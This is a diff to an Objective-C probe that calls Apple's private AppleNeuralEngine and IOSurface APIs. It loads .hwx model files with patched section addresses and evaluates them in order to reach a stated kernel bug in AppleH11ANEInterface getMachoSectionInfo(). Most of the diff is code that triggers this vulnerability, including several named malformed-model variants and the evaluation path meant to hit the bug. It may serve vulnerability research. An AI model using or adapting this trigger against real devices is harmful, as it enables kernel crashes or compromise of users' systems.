@@ -8,28 +8,51 @@
 #import <objc/message.h>
 #import <objc/runtime.h>
 
-// Private AppleNeuralEngine API probe.
+// Private AppleNeuralEngine + IOSurface probe.
 //
-// This loads a precompiled BEEFFACE (.hwx) ANE program through
-// _ANEModel/_ANEClient.  The .hwx variants have their section virtual
-// addresses patched; the kernel AppleH11ANEInterface getMachoSectionInfo()
-// bug is reached while the model is loaded/prepared.
+// The precompiled .hwx is loaded through _ANEModel/_ANEClient, then evaluated
+// with an _ANERequest built from IOSurfaces.  The vulnerable
+// getMachoSectionInfo() path is in the inference/BAR setup, not in loadModel.
+
+typedef void *IOSurfaceRef;
+typedef IOSurfaceRef (*IOSurfaceCreateFn)(CFDictionaryRef);
+static IOSurfaceCreateFn gIOSCreate = NULL;
+
+static BOOL ANE_LoadIOSurface(void) {
+    static dispatch_once_t once;
+    dispatch_once(&once, ^{
+        void *h = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_NOW);
+        if (h) gIOSCreate = (IOSurfaceCreateFn)dlsym(h, "IOSurfaceCreate");
+    });
+    return gIOSCreate != NULL;
+}
+
+static IOSurfaceRef ANE_MakeSurface(size_t bytes) {
+    if (!gIOSCreate) return NULL;
+    NSDictionary *props = @{
+        @"IOSurfaceWidth": @(bytes),
+        @"IOSurfaceHeight": @1,
+        @"IOSurfaceBytesPerElement": @1,
+        @"IOSurfaceBytesPerRow": @(bytes),
+        @"IOSurfaceAllocSize": @(bytes),
+        @"IOSurfacePixelFormat": @0,
+    };
+    return gIOSCreate((__bridge CFDictionaryRef)props);
+}
 
 static NSString *ANE_PathForBase(NSString *base) {
     NSBundle *b = [NSBundle mainBundle];
-    // New layout: each variant is a folder reference containing
-    // model.espresso.net / model.H15.espresso.hwx.
     NSString *p = [b pathForResource:base ofType:nil inDirectory:@"ane_models"];
     if (!p) p = [b pathForResource:base ofType:nil];
     if (!p) {
-        // Old flat layout fallback.
         NSString *hwx = [b pathForResource:base ofType:@"hwx"];
         if (hwx) p = [hwx stringByDeletingLastPathComponent];
     }
     return p;
 }
 
-static BOOL ANE_LoadBase(NSString *base, NSString *tag) {
+// Load the model and return the live client/model objects.
+static BOOL ANE_OpenBase(NSString *base, NSString *tag, id *outClient, id *outModel) {
     ProbeLog *log = [ProbeLog shared];
     void *h = dlopen("/System/Library/PrivateFrameworks/AppleNeuralEngine.framework/AppleNeuralEngine", RTLD_NOW);
     if (!h) {
@@ -40,23 +63,19 @@ static BOOL ANE_LoadBase(NSString *base, NSString *tag) {
     Class modelClass = NSClassFromString(@"_ANEModel");
     Class clientClass = NSClassFromString(@"_ANEClient");
     if (!modelClass || !clientClass) {
-        [log log:@"ANE %@: classes missing model=%p client=%p", base, (__bridge void *)modelClass, (__bridge void *)clientClass];
+        [log log:@"ANE %@: classes missing", base];
         return NO;
     }
 
     NSString *path = ANE_PathForBase(base);
     if (!path) {
-        [log log:@"ANE %@: resource not found", base];
+        [log log:@"ANE %@: model bundle not found", base];
         return NO;
     }
     NSURL *url = [NSURL fileURLWithPath:path isDirectory:YES];
     [log log:@"ANE %@: model dir=%@", base, path];
 
     SEL modelSel = sel_registerName("modelAtURL:key:");
-    if (![modelClass respondsToSelector:modelSel]) {
-        [log log:@"ANE %@: _ANEModel lacks modelAtURL:key:", base];
-        return NO;
-    }
     id model = ((id (*)(id, SEL, id, id))objc_msgSend)(modelClass, modelSel, url, tag);
     if (!model) {
         [log log:@"ANE %@: modelAtURL returned nil", base];
@@ -64,7 +83,6 @@ static BOOL ANE_LoadBase(NSString *base, NSString *tag) {
     }
 
     // -[_ANEClient init] is a stub that always returns nil in this build.
-    // The designated initializer is initWithRestrictedAccessAllowed:.
     SEL initSel = sel_registerName("initWithRestrictedAccessAllowed:");
     id client = nil;
     if ([clientClass instancesRespondToSelector:initSel]) {
@@ -76,10 +94,6 @@ static BOOL ANE_LoadBase(NSString *base, NSString *tag) {
             client = ((id (*)(id, SEL, BOOL))objc_msgSend)(alloc, initSel, YES);
             [log log:@"ANE %@: initWithRestrictedAccessAllowed:YES -> %p", base, (__bridge void *)client];
         }
-    } else {
-        client = ((id (*)(id, SEL))objc_msgSend)(
-            ((id (*)(id, SEL))objc_msgSend)(clientClass, sel_registerName("alloc")),
-            sel_registerName("init"));
     }
     if (!client) {
         [log log:@"ANE %@: _ANEClient initialization returned nil", base];
@@ -106,31 +120,126 @@ static BOOL ANE_LoadBase(NSString *base, NSString *tag) {
             client, loadSel, model, opts, 0x19, &err);
         ok = (err == nil);
     } else {
-        [log log:@"ANE %@: unsupported return encoding, skip call", base];
+        [log log:@"ANE %@: unsupported loadModel return encoding", base];
+        return NO;
+    }
+    [log log:@"ANE %@: loadModel ok=%d err=%@", base, ok, err.localizedDescription ?: @"nil"];
+    if (!ok) return NO;
+
+    *outClient = client;
+    *outModel = model;
+    return YES;
+}
+
+// The model's input is t_0 (k=6, w=48, h=48); output is output_uv
+// (k=1, w=192, h=192).  Try fp16 first, then fp32.
+static BOOL ANE_TryEval(id client, id model, NSUInteger elemBytes, NSString *tag) {
+    ProbeLog *log = [ProbeLog shared];
+    Class reqClass = NSClassFromString(@"_ANERequest");
+    Class ioClass = NSClassFromString(@"_ANEIOSurfaceObject");
+    if (!reqClass || !ioClass) {
+        [log log:@"ANE %@: _ANERequest/_ANEIOSurfaceObject missing", tag];
         return NO;
     }
 
-    [log log:@"ANE %@: loadModel ok=%d err=%@", base, ok, err.localizedDescription ?: @"nil"];
+    size_t inBytes = (size_t)6 * 48 * 48 * elemBytes;
+    size_t outBytes = (size_t)192 * 192 * elemBytes;
+    IOSurfaceRef inSurface = ANE_MakeSurface(inBytes);
+    IOSurfaceRef outSurface = ANE_MakeSurface(outBytes);
+    if (!inSurface || !outSurface) {
+        [log log:@"ANE %@: IOSurfaceCreate failed in=%zu out=%zu", tag, inBytes, outBytes];
+        if (inSurface) CFRelease((CFTypeRef)inSurface);
+        if (outSurface) CFRelease((CFTypeRef)outSurface);
+        return NO;
+    }
+
+    id wIn = ((id (*)(id, SEL, void *))objc_msgSend)(
+        ioClass, sel_registerName("objectWithIOSurface:"), inSurface);
+    id wOut = ((id (*)(id, SEL, void *))objc_msgSend)(
+        ioClass, sel_registerName("objectWithIOSurface:"), outSurface);
+    if (!wIn || !wOut) {
+        [log log:@"ANE %@: _ANEIOSurfaceObject wrap failed", tag];
+        CFRelease((CFTypeRef)inSurface);
+        CFRelease((CFTypeRef)outSurface);
+        return NO;
+    }
+
+    SEL reqSel = sel_registerName(
+        "requestWithInputs:inputIndices:outputs:outputIndices:weightsBuffer:perfStats:procedureIndex:");
+    id req = ((id (*)(id, SEL, id, id, id, id, id, id, id))objc_msgSend)(
+        reqClass, reqSel,
+        @[wIn], @[@0], @[wOut], @[@0], nil, nil, @0);
+    if (!req) {
+        [log log:@"ANE %@: _ANERequest creation failed", tag];
+        CFRelease((CFTypeRef)inSurface);
+        CFRelease((CFTypeRef)outSurface);
+        return NO;
+    }
+
+    SEL evalSel = sel_registerName("evaluateWithModel:options:request:qos:error:");
+    Method m = class_getInstanceMethod([client class], evalSel);
+    if (!m) {
+        [log log:@"ANE %@: _ANEClient lacks evaluateWithModel", tag];
+        CFRelease((CFTypeRef)inSurface);
+        CFRelease((CFTypeRef)outSurface);
+        return NO;
+    }
+    const char *enc = method_getTypeEncoding(m);
+    [log log:@"ANE %@: evaluate encoding=%s elem=%lu in=%zu out=%zu",
+        tag, enc ?: "?", (unsigned long)elemBytes, inBytes, outBytes];
+
+    NSError *err = nil;
+    BOOL ok = NO;
+    if (enc && enc[0] == 'B') {
+        ok = ((BOOL (*)(id, SEL, id, id, id, unsigned int, NSError **))objc_msgSend)(
+            client, evalSel, model, @{}, req, 0x19, &err);
+    } else if (enc && enc[0] == 'v') {
+        ((void (*)(id, SEL, id, id, id, unsigned int, NSError **))objc_msgSend)(
+            client, evalSel, model, @{}, req, 0x19, &err);
+        ok = (err == nil);
+    } else {
+        [log log:@"ANE %@: unsupported evaluate return encoding", tag];
+        CFRelease((CFTypeRef)inSurface);
+        CFRelease((CFTypeRef)outSurface);
+        return NO;
+    }
+
+    [log log:@"ANE %@: evaluate ok=%d err=%@", tag, ok, err.localizedDescription ?: @"nil"];
+    CFRelease((CFTypeRef)inSurface);
+    CFRelease((CFTypeRef)outSurface);
     return ok;
 }
 
-static BOOL ANE_LoadGate(NSString *base, NSString *tag) {
-    NSUserDefaults *d = [NSUserDefaults standardUserDefaults];
-    if (![d boolForKey:@"aneLoadOK"]) {
-        [[ProbeLog shared] log:@"ANE %@: skipped (ane_original load failed)", base];
+static BOOL ANE_EvalBase(NSString *base, NSString *tag) {
+    id client = nil;
+    id model = nil;
+    if (!ANE_OpenBase(base, tag, &client, &model)) return NO;
+    if (!ANE_LoadIOSurface()) {
+        [[ProbeLog shared] log:@"ANE %@: IOSurface unavailable", tag];
         return NO;
     }
-    return ANE_LoadBase(base, tag);
+    if (ANE_TryEval(client, model, 2, tag)) return YES;
+    [[ProbeLog shared] log:@"ANE %@: fp16 evaluate failed, retry fp32", tag];
+    return ANE_TryEval(client, model, 4, tag);
+}
+
+static BOOL ANE_EvalGate(NSString *base, NSString *tag) {
+    NSUserDefaults *d = [NSUserDefaults standardUserDefaults];
+    if (![d boolForKey:@"aneLoadOK"]) {
+        [[ProbeLog shared] log:@"ANE %@: skipped (ane_original evaluate failed)", base];
+        return NO;
+    }
+    return ANE_EvalBase(base, tag);
 }
 
 void ProbeANE_Load(void) {
-    BOOL ok = ANE_LoadBase(@"ane_original", @"ane_original");
+    BOOL ok = ANE_EvalBase(@"ane_original", @"ane_original");
     [[NSUserDefaults standardUserDefaults] setBool:ok forKey:@"aneLoadOK"];
     [[NSUserDefaults standardUserDefaults] synchronize];
     [[ProbeLog shared] log:@"ANE original gate=%d", ok];
 }
 
-void ProbeANE_TextKernel(void)   { ANE_LoadGate(@"ane_text_kernel", @"ane_text_kernel"); }
-void ProbeANE_TextANE(void)      { ANE_LoadGate(@"ane_text_ane", @"ane_text_ane"); }
-void ProbeANE_FVMLibKernel(void) { ANE_LoadGate(@"ane_fvmlib_kernel", @"ane_fvmlib_kernel"); }
-void ProbeANE_AllKernel(void)    { ANE_LoadGate(@"ane_all_kernel", @"ane_all_kernel"); }
+void ProbeANE_TextKernel(void)   { ANE_EvalGate(@"ane_text_kernel", @"ane_text_kernel"); }
+void ProbeANE_TextANE(void)      { ANE_EvalGate(@"ane_text_ane", @"ane_text_ane"); }
+void ProbeANE_FVMLibKernel(void) { ANE_EvalGate(@"ane_fvmlib_kernel", @"ane_fvmlib_kernel"); }
+void ProbeANE_AllKernel(void)    { ANE_EvalGate(@"ane_all_kernel", @"ane_all_kernel"); }
